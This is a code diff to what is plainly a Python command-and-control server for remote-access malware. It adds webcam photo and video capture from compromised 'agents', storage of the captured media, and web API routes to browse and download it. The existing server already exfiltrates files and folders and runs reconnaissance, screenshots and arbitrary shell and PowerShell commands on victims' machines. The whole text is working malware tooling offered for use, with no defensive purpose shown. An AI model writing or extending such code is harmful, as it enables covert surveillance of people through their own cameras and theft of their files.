@@ -19,10 +19,13 @@ sessions = {}
 outputs = defaultdict(list)
 file_history = defaultdict(list)
 folder_history = defaultdict(list)
+webcam_history = defaultdict(list)
 downloads = {}
 loop = None
 DL_DIR = Path("downloads")
+WC_DIR = DL_DIR / "webcam"
 DL_DIR.mkdir(exist_ok=True)
+WC_DIR.mkdir(exist_ok=True)
 
 async def handle_agent(reader, writer):
     addr = writer.get_extra_info("peername")
@@ -56,16 +59,28 @@ async def handle_agent(reader, writer):
                     path = DL_DIR / name
                     path.write_bytes(raw)
                     downloads[name] = str(path)
-                    is_folder = frame.get("output") == "folder_download" or (name.endswith(".zip") and "folder" in name.lower())
+                    kind = frame.get("output", "")
+                    is_folder = kind == "folder_download" or (name.endswith(".zip") and "folder" in name.lower())
+                    is_webcam = kind in ("webcam_photo", "webcam_video")
                     entry = {
                         "dir": "DOWN", "name": name, "remote": frame.get("filename", name),
                         "status": "ok", "ts": time.strftime("%H:%M:%S"), "size": len(raw)
                     }
-                    if is_folder:
+                    if is_webcam:
+                        wc_path = WC_DIR / name
+                        wc_path.write_bytes(raw)
+                        downloads[name] = str(wc_path)
+                        webcam_history[aid].append({
+                            "ts": time.strftime("%H:%M:%S"), "type": "PHOTO" if kind == "webcam_photo" else "VIDEO",
+                            "name": name, "size": len(raw), "url": f"/api/webcam_file/{name}"
+                        })
+                        out = f"webcam saved: {name} ({len(raw)} bytes)"
+                    elif is_folder:
                         folder_history[aid].append(entry)
+                        out = f"folder download ok: {name} ({len(raw)} bytes)"
                     else:
                         file_history[aid].append(entry)
-                    out = f"{'folder ' if is_folder else ''}download ok: {name} ({len(raw)} bytes)"
+                        out = f"download ok: {name} ({len(raw)} bytes)"
                 if aid:
                     outputs[aid].append({"ts": time.strftime("%H:%M:%S"), "cmd": "result", "out": out})
                     if len(outputs[aid]) > 200:
@@ -104,7 +119,7 @@ async def dispatch(agent_id, mode, cmd="", extra=None):
 
 async def cli():
     current = None
-    print("CLI: agents | use <id> | sysinfo | pslist | recon | screenshot | cmd <...> | ps <...> | exit")
+    print("CLI: agents | use <id> | sysinfo | pslist | recon | screenshot | webcam_photo | webcam_video | cmd <...> | ps <...> | exit")
     while True:
         line = await asyncio.get_event_loop().run_in_executor(None, input, "c2> ")
         line = line.strip()
@@ -120,7 +135,7 @@ async def cli():
         elif cmd == "exit":
             break
         elif current and current in sessions:
-            if cmd in ("sysinfo", "pslist", "recon", "screenshot"):
+            if cmd in ("sysinfo", "pslist", "recon", "screenshot", "webcam_photo", "webcam_video"):
                 await dispatch(current, cmd)
             elif cmd == "cmd":
                 await dispatch(current, "cmd", arg)
@@ -161,6 +176,17 @@ def start_web(port=8080):
     @app.route("/api/folders/<aid>")
     def api_folders_agent(aid):
         return jsonify(folder_history.get(aid, []))
+
+    @app.route("/api/webcam/<aid>")
+    def api_webcam_agent(aid):
+        return jsonify(webcam_history.get(aid, []))
+
+    @app.route("/api/webcam_file/<name>")
+    def api_webcam_file(name):
+        p = downloads.get(name)
+        if not p or not Path(p).is_file():
+            return "not found", 404
+        return send_file(p)
 
     @app.route("/api/folder/download", methods=["POST"])
     def api_folder_dl():
